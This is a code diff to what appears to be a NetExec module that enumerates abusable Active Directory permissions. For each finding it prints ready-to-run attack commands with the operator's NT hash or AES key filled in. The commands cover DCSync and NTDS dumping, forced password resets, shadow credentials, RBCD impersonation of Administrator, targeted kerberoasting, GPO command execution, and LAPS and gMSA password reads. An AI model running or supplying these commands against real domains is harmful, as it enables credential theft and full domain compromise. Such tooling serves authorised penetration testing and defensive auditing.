@@ -104,120 +104,219 @@ OBJECT_CLASS_FILTERS = {
 }
 
 
-def _abuse_info(rights, obj_type, target, dc, domain, user):
+def _detect_auth(connection):
+    """Detect authentication method from the netexec connection object."""
+    use_kcache = getattr(connection, 'use_kcache', False)
+    aes_key = getattr(connection, 'aesKey', '') or ''
+    nthash = getattr(connection, 'nthash', '') or ''
+    kerberos = getattr(connection, 'kerberos', False)
+
+    if use_kcache:
+        return {"method": "ccache"}
+    if aes_key:
+        return {"method": "aeskey", "aes_key": aes_key}
+    if nthash:
+        return {"method": "hash", "nthash": nthash}
+    if kerberos:
+        return {"method": "kerbpass"}
+    return {"method": "password"}
+
+
+def _impacket_auth(d, u, auth, target=None):
+    """Auth string for impacket tools. Optional target appended as @target."""
+    m = auth["method"]
+    at = f"@{target}" if target else ""
+    if m == "ccache":
+        return f"{d}/{u}{at} -k -no-pass"
+    if m == "aeskey":
+        return f"{d}/{u}{at} -k -aesKey {auth['aes_key']}"
+    if m == "hash":
+        return f"{d}/{u}{at} -hashes :{auth['nthash']}"
+    if m == "kerbpass":
+        return f"{d}/{u}:<PASS>{at} -k"
+    return f"{d}/{u}:<PASS>{at}"
+
+
+def _certipy_auth(d, u, auth):
+    m = auth["method"]
+    if m == "ccache":
+        return f"-u {u}@{d} -no-pass -k"
+    if m == "aeskey":
+        return f"-u {u}@{d} -key {auth['aes_key']} -k"
+    if m == "hash":
+        return f"-u {u}@{d} -hashes :{auth['nthash']}"
+    return f"-u {u}@{d} -p <PASS>"
+
+
+def _nxc_auth(u, auth):
+    m = auth["method"]
+    if m == "ccache":
+        return f"-u {u} -k --use-kcache"
+    if m == "aeskey":
+        return f"-u {u} -k --aes-key {auth['aes_key']}"
+    if m == "hash":
+        return f"-u {u} -H {auth['nthash']}"
+    if m == "kerbpass":
+        return f"-u {u} -p <PASS> -k"
+    return f"-u {u} -p <PASS>"
+
+
+def _netrpc_auth(d, u, auth, dc):
+    m = auth["method"]
+    if m == "ccache":
+        return f"-k -S {dc}"
+    if m == "aeskey":
+        return f"-k -S {dc}"
+    if m == "hash":
+        return f"-U \"{d}/{u}%{auth['nthash']}\" --pw-nt-hash -S {dc}"
+    if m == "kerbpass":
+        return f"-U \"{d}/{u}\" -k -S {dc}"
+    return f"-U \"{d}/{u}\" -S {dc}"
+
+
+def _bloodyad_auth(d, u, auth, dc):
+    m = auth["method"]
+    if m == "ccache":
+        return f"-d {d} -u {u} -k --host {dc}"
+    if m == "aeskey":
+        return f"-d {d} -u {u} --aes-key {auth['aes_key']} --host {dc}"
+    if m == "hash":
+        return f"-d {d} -u {u} --hashes :{auth['nthash']} --host {dc}"
+    return f"-d {d} -u {u} -p <PASS> --host {dc}"
+
+
+def _script_auth(d, u, auth):
+    """Auth flags for Python scripts (targetedKerberoast, pywhisker, pyGPOAbuse)."""
+    m = auth["method"]
+    if m == "ccache":
+        return f"-d {d} -u {u} --no-pass"
+    if m == "aeskey":
+        return f"-d {d} -u {u} -aesKey {auth['aes_key']}"
+    if m == "hash":
+        return f"-d {d} -u {u} --hashes :{auth['nthash']}"
+    return f"-d {d} -u {u} -p <PASS>"
+
+
+def _abuse_info(rights, obj_type, target, dc, domain, user, auth):
     """Return exploitation guidance lines for a set of rights on a target, like BloodHound Abuse Info."""
     lines = []
     t = target
     u = user
     d = domain
+    ia = _impacket_auth(d, u, auth)
+    ca = _certipy_auth(d, u, auth)
+    na = _nxc_auth(u, auth)
+    ra = _netrpc_auth(d, u, auth, dc)
+    ba = _bloodyad_auth(d, u, auth, dc)
+    sa = _script_auth(d, u, auth)
 
     if "GenericAll" in rights:
         if obj_type == "user":
             lines.append(f"  [GenericAll on User] Full control over {t}. You can:")
-            lines.append(f"    - Force password reset:  net rpc password \"{t}\" \"NewPass123!\" -U \"{d}/{u}\" -S {dc}")
-            lines.append(f"    - Targeted kerberoast:   python3 targetedKerberoast.py -d {d} -u {u} -p <PASS> --request-user {t}")
-            lines.append(f"    - Shadow Credentials:    certipy shadow auto -u {u}@{d} -p <PASS> -account {t}")
+            lines.append(f"    - Force password reset:  net rpc password \"{t}\" \"NewPass123!\" {ra}")
+            lines.append(f"    - Targeted kerberoast:   python3 targetedKerberoast.py {sa} --request-user {t}")
+            lines.append(f"    - Shadow Credentials:    certipy shadow auto {ca} -account {t}")
         elif obj_type == "computer":
             lines.append(f"  [GenericAll on Computer] Full control over {t}. You can:")
-            lines.append(f"    - RBCD attack:  impacket-rbcd -delegate-from <CONTROLLED$> -delegate-to {t} -action write {d}/{u}:<PASS>")
+            lines.append(f"    - RBCD attack:  impacket-rbcd -delegate-from <CONTROLLED$> -delegate-to {t} -action write {ia}")
             lines.append(f"                    impacket-getST -spn cifs/{t} -impersonate Administrator {d}/<CONTROLLED$>:<PASS>")
-            lines.append(f"    - Shadow Creds: certipy shadow auto -u {u}@{d} -p <PASS> -account {t}")
+            lines.append(f"    - Shadow Creds: certipy shadow auto {ca} -account {t}")
         elif obj_type == "group":
             lines.append(f"  [GenericAll on Group] Full control over {t}. You can:")
-            lines.append(f"    - Add yourself: net rpc group addmem \"{t}\" \"{u}\" -U \"{d}/{u}\" -S {dc}")
-            lines.append(f"    - Or via LDAP: nxc ldap {dc} -u {u} -p <PASS> -M group-mem -o GROUP=\"{t}\" USER=\"{u}\" ACTION=add")
+            lines.append(f"    - Add yourself: net rpc group addmem \"{t}\" \"{u}\" {ra}")
+            lines.append(f"    - Or via LDAP: nxc ldap {dc} {na} -M group-mem -o GROUP=\"{t}\" USER=\"{u}\" ACTION=add")
         elif obj_type == "domain":
             lines.append(f"  [GenericAll on Domain] Full control over the domain object. You can:")
-            lines.append(f"    - DCSync: impacket-secretsdump {d}/{u}:<PASS>@{dc}")
-            lines.append(f"    - Or:     nxc smb {dc} -u {u} -p <PASS> --ntds")
+            lines.append(f"    - DCSync: impacket-secretsdump {_impacket_auth(d, u, auth, dc)}")
+            lines.append(f"    - Or:     nxc smb {dc} {na} --ntds")
         elif obj_type == "gpo":
             lines.append(f"  [GenericAll on GPO] Full control over GPO {t}. You can:")
-            lines.append(f"    - Abuse GPO: pyGPOAbuse.py -gpo-id \"{t}\" -u {u} -p <PASS> -d {d} -command <CMD>")
+            lines.append(f"    - Abuse GPO: pyGPOAbuse.py -gpo-id \"{t}\" {sa} -command <CMD>")
         elif obj_type == "ou":
             lines.append(f"  [GenericAll on OU] Full control over OU {t}. Inherit rights to all child objects.")
 
     if "GenericWrite" in rights:
         if obj_type == "user":
             lines.append(f"  [GenericWrite on User] Write to any attribute of {t}. You can:")
-            lines.append(f"    - Targeted kerberoast: python3 targetedKerberoast.py -d {d} -u {u} -p <PASS> --request-user {t}")
-            lines.append(f"    - Shadow Credentials:  certipy shadow auto -u {u}@{d} -p <PASS> -account {t}")
+            lines.append(f"    - Targeted kerberoast: python3 targetedKerberoast.py {sa} --request-user {t}")
+            lines.append(f"    - Shadow Credentials:  certipy shadow auto {ca} -account {t}")
             lines.append(f"    - Logon script:        Set scriptPath via LDAP to execute code at next logon")
         elif obj_type == "computer":
             lines.append(f"  [GenericWrite on Computer] Write to any attribute of {t}. You can:")
-            lines.append(f"    - RBCD attack:  impacket-rbcd -delegate-from <CONTROLLED$> -delegate-to {t} -action write {d}/{u}:<PASS>")
-            lines.append(f"    - Shadow Creds: certipy shadow auto -u {u}@{d} -p <PASS> -account {t}")
+            lines.append(f"    - RBCD attack:  impacket-rbcd -delegate-from <CONTROLLED$> -delegate-to {t} -action write {ia}")
+            lines.append(f"    - Shadow Creds: certipy shadow auto {ca} -account {t}")
         elif obj_type == "group":
             lines.append(f"  [GenericWrite on Group] Write attributes of {t}. You can:")
-            lines.append(f"    - Add member: net rpc group addmem \"{t}\" \"{u}\" -U \"{d}/{u}\" -S {dc}")
+            lines.append(f"    - Add member: net rpc group addmem \"{t}\" \"{u}\" {ra}")
 
     if "WriteOwner" in rights:
         lines.append(f"  [WriteOwner] Can change owner of {t} to yourself, then grant yourself full control:")
-        lines.append(f"    - impacket-owneredit -new-owner {u} -target {t} -action write {d}/{u}:<PASS>")
-        lines.append(f"    - impacket-dacledit -target {t} -action write -rights FullControl -principal {u} {d}/{u}:<PASS>")
+        lines.append(f"    - impacket-owneredit -new-owner {u} -target {t} -action write {ia}")
+        lines.append(f"    - impacket-dacledit -target {t} -action write -rights FullControl -principal {u} {ia}")
 
     if "WriteDACL" in rights:
         lines.append(f"  [WriteDACL] Can modify the DACL of {t}. Grant yourself any rights:")
-        lines.append(f"    - Grant FullControl: impacket-dacledit -target {t} -action write -rights FullControl -principal {u} {d}/{u}:<PASS>")
+        lines.append(f"    - Grant FullControl: impacket-dacledit -target {t} -action write -rights FullControl -principal {u} {ia}")
         if obj_type == "domain":
-            lines.append(f"    - Grant DCSync:      impacket-dacledit -target-dn \"{target}\" -action write -rights DCSync -principal {u} {d}/{u}:<PASS>")
+            lines.append(f"    - Grant DCSync:      impacket-dacledit -target-dn \"{target}\" -action write -rights DCSync -principal {u} {ia}")
 
     if "ForceChangePassword" in rights:
         lines.append(f"  [ForceChangePassword] Can reset {t}'s password without knowing the old one:")
-        lines.append(f"    - net rpc password \"{t}\" \"NewPass123!\" -U \"{d}/{u}\" -S {dc}")
-        lines.append(f"    - Or: nxc smb {dc} -u {u} -p <PASS> -M change-password -o USER={t} NEWPASS=NewPass123!")
+        lines.append(f"    - net rpc password \"{t}\" \"NewPass123!\" {ra}")
+        lines.append(f"    - Or: nxc smb {dc} {na} -M change-password -o USER={t} NEWPASS=NewPass123!")
 
     if "AddMember" in rights:
         lines.append(f"  [AddMember] Can add members to group {t}:")
-        lines.append(f"    - net rpc group addmem \"{t}\" \"{u}\" -U \"{d}/{u}\" -S {dc}")
-        lines.append(f"    - Or via bloodyAD: bloodyAD -d {d} -u {u} -p <PASS> --host {dc} add groupMember {t} {u}")
+        lines.append(f"    - net rpc group addmem \"{t}\" \"{u}\" {ra}")
+        lines.append(f"    - Or via bloodyAD: bloodyAD {ba} add groupMember {t} {u}")
 
     if "DCSync-GetChanges" in rights or "DCSync-GetChangesAll" in rights:
         lines.append(f"  [DCSync] Replication rights on the domain. If you have BOTH GetChanges + GetChangesAll:")
-        lines.append(f"    - impacket-secretsdump {d}/{u}:<PASS>@{dc}")
-        lines.append(f"    - Or: nxc smb {dc} -u {u} -p <PASS> --ntds")
+        lines.append(f"    - impacket-secretsdump {_impacket_auth(d, u, auth, dc)}")
+        lines.append(f"    - Or: nxc smb {dc} {na} --ntds")
 
     if "RBCD" in rights:
         lines.append(f"  [RBCD] Can write msDS-AllowedToActOnBehalfOfOtherIdentity on {t}:")
-        lines.append(f"    - impacket-rbcd -delegate-from <CONTROLLED$> -delegate-to {t} -action write {d}/{u}:<PASS>")
+        lines.append(f"    - impacket-rbcd -delegate-from <CONTROLLED$> -delegate-to {t} -action write {ia}")
         lines.append(f"    - impacket-getST -spn cifs/{t} -impersonate Administrator {d}/<CONTROLLED$>:<PASS>")
 
     if "ShadowCredentials" in rights:
         lines.append(f"  [Shadow Credentials] Can write msDS-KeyCredentialLink on {t}:")
-        lines.append(f"    - certipy shadow auto -u {u}@{d} -p <PASS> -account {t}")
-        lines.append(f"    - Or: pywhisker.py -d {d} -u {u} -p <PASS> -t {t} --action add")
+        lines.append(f"    - certipy shadow auto {ca} -account {t}")
+        lines.append(f"    - Or: pywhisker.py {sa} -t {t} --action add")
 
     if "TargetedKerberoast" in rights:
         lines.append(f"  [Targeted Kerberoast] Can write servicePrincipalName on {t}:")
-        lines.append(f"    - python3 targetedKerberoast.py -d {d} -u {u} -p <PASS> --request-user {t}")
-        lines.append(f"    - Or set SPN manually then: impacket-GetUserSPNs {d}/{u}:<PASS> -request -target-user {t}")
+        lines.append(f"    - python3 targetedKerberoast.py {sa} --request-user {t}")
+        lines.append(f"    - Or set SPN manually then: impacket-GetUserSPNs {ia} -request -target-user {t}")
 
     if "AllExtendedRights" in rights and not any(r in rights for r in ("GenericAll", "ForceChangePassword", "DCSync-GetChanges", "DCSync-GetChangesAll")):
         if obj_type == "user":
             lines.append(f"  [AllExtendedRights on User] Includes ForceChangePassword and more:")
-            lines.append(f"    - net rpc password \"{t}\" \"NewPass123!\" -U \"{d}/{u}\" -S {dc}")
+            lines.append(f"    - net rpc password \"{t}\" \"NewPass123!\" {ra}")
         elif obj_type == "domain":
             lines.append(f"  [AllExtendedRights on Domain] Includes DCSync if combined with other rights:")
-            lines.append(f"    - impacket-secretsdump {d}/{u}:<PASS>@{dc}")
+            lines.append(f"    - impacket-secretsdump {_impacket_auth(d, u, auth, dc)}")
         elif obj_type == "computer":
             lines.append(f"  [AllExtendedRights on Computer] Can read LAPS passwords if present:")
-            lines.append(f"    - nxc ldap {dc} -u {u} -p <PASS> -M laps -o COMPUTER={t}")
+            lines.append(f"    - nxc ldap {dc} {na} -M laps -o COMPUTER={t}")
 
     if "WriteProperties" in rights and not any(r in rights for r in ("GenericAll", "GenericWrite")):
         if obj_type == "user":
             lines.append(f"  [WriteProperties on User] Can write attributes of {t}:")
-            lines.append(f"    - Targeted kerberoast: python3 targetedKerberoast.py -d {d} -u {u} -p <PASS> --request-user {t}")
-            lines.append(f"    - Shadow Credentials:  certipy shadow auto -u {u}@{d} -p <PASS> -account {t}")
+            lines.append(f"    - Targeted kerberoast: python3 targetedKerberoast.py {sa} --request-user {t}")
+            lines.append(f"    - Shadow Credentials:  certipy shadow auto {ca} -account {t}")
         elif obj_type == "computer":
             lines.append(f"  [WriteProperties on Computer] Can write attributes of {t}:")
-            lines.append(f"    - RBCD: impacket-rbcd -delegate-from <CONTROLLED$> -delegate-to {t} -action write {d}/{u}:<PASS>")
+            lines.append(f"    - RBCD: impacket-rbcd -delegate-from <CONTROLLED$> -delegate-to {t} -action write {ia}")
         elif obj_type == "group":
             lines.append(f"  [WriteProperties on Group] Can modify group attributes of {t}:")
-            lines.append(f"    - Add member: bloodyAD -d {d} -u {u} -p <PASS> --host {dc} add groupMember {t} {u}")
+            lines.append(f"    - Add member: bloodyAD {ba} add groupMember {t} {u}")
 
     if "Self" in rights and not any(r in rights for r in ("GenericAll", "GenericWrite")):
         if obj_type == "group":
             lines.append(f"  [Self on Group] Can add yourself to group {t}:")
-            lines.append(f"    - net rpc group addmem \"{t}\" \"{u}\" -U \"{d}/{u}\" -S {dc}")
+            lines.append(f"    - net rpc group addmem \"{t}\" \"{u}\" {ra}")
 
     return lines
 
@@ -261,6 +360,7 @@ class NXCModule:
         self.domain = connection.domain
         self.dc = connection.host
         self.user = principal_name
+        self.auth = _detect_auth(connection)
 
         context.log.display(f"Enumerating DACL abuses for principal: {self.domain}\\{principal_name}")
 
@@ -290,6 +390,9 @@ class NXCModule:
         for obj_type in target_types:
             findings = self._scan_object_type(obj_type, principal_sids)
             total_findings += len(findings)
+
+        gmsa_findings = self._scan_gmsa(principal_sids)
+        total_findings += len(gmsa_findings)
 
         if total_findings == 0:
             context.log.display("No abusable DACL entries found for this principal.")
@@ -480,11 +583,69 @@ class NXCModule:
         self.context.log.debug(f"  {obj_type}: {obj_count} objects, {sd_count} with security descriptors, {len(findings)} abusable")
 
         for sam, dn, otype, rights in findings:
+            if sam.lower() == self.user.lower():
+                self.context.log.debug(f"Skipping self-referential DACL entry: {sam}")
+                continue
             rights_str = ", ".join(sorted(rights))
             self.context.log.highlight(f"{rights_str} on {otype.upper()} {sam}")
-            abuse_lines = _abuse_info(rights, otype, sam, self.dc, self.domain, self.user)
+            abuse_lines = _abuse_info(rights, otype, sam, self.dc, self.domain, self.user, self.auth)
             for line in abuse_lines:
                 self.context.log.display(line)
+
+        return findings
+
+    def _scan_gmsa(self, principal_sids):
+        """Check if the principal can read any gMSA passwords via msDS-GroupMSAMembership."""
+        findings = []
+        try:
+            resp = self.connection.search(
+                searchFilter="(objectClass=msDS-GroupManagedServiceAccount)",
+                attributes=["distinguishedName", "sAMAccountName", "msDS-GroupMSAMembership"],
+            )
+        except Exception as e:
+            self.context.log.debug(f"Error searching for gMSA objects: {e}")
+            return findings
+
+        parsed = parse_result_attributes(resp)
+        if not parsed:
+            return findings
+
+        self.context.log.info(f"Found {len(parsed)} gMSA objects, checking msDS-GroupMSAMembership...")
+
+        na = _nxc_auth(self.user, self.auth)
+        ba = _bloodyad_auth(self.domain, self.user, self.auth, self.dc)
+
+        for entry in parsed:
+            sam = entry.get("sAMAccountName", "UNKNOWN")
+            dn = entry.get("distinguishedName", "UNKNOWN")
+            gmsa_sd_raw = entry.get("msDS-GroupMSAMembership")
+            if not gmsa_sd_raw:
+                continue
+
+            try:
+                sd = ldaptypes.SR_SECURITY_DESCRIPTOR(data=gmsa_sd_raw)
+            except Exception:
+                continue
+
+            try:
+                dacl = sd["Dacl"]
+            except (KeyError, IndexError):
+                continue
+            if dacl is None:
+                continue
+
+            for ace in dacl["Data"]:
+                ace_type = ace["TypeName"]
+                if ace_type not in ("ACCESS_ALLOWED_ACE", "ACCESS_ALLOWED_OBJECT_ACE"):
+                    continue
+                sid = ace["Ace"]["Sid"].formatCanonical()
+                if sid in principal_sids and sid not in DEFAULT_SIDS:
+                    findings.append(sam)
+                    self.context.log.highlight(f"ReadGMSAPassword on GMSA {sam}")
+                    self.context.log.display(f"  [ReadGMSAPassword] Can read the gMSA password of {sam}:")
+                    self.context.log.display(f"    - nxc ldap {self.dc} {na} --gmsa")
+                    self.context.log.display(f"    - bloodyAD {ba} get object '{sam}' --attr msDS-ManagedPassword")
+                    break
 
         return findings
 
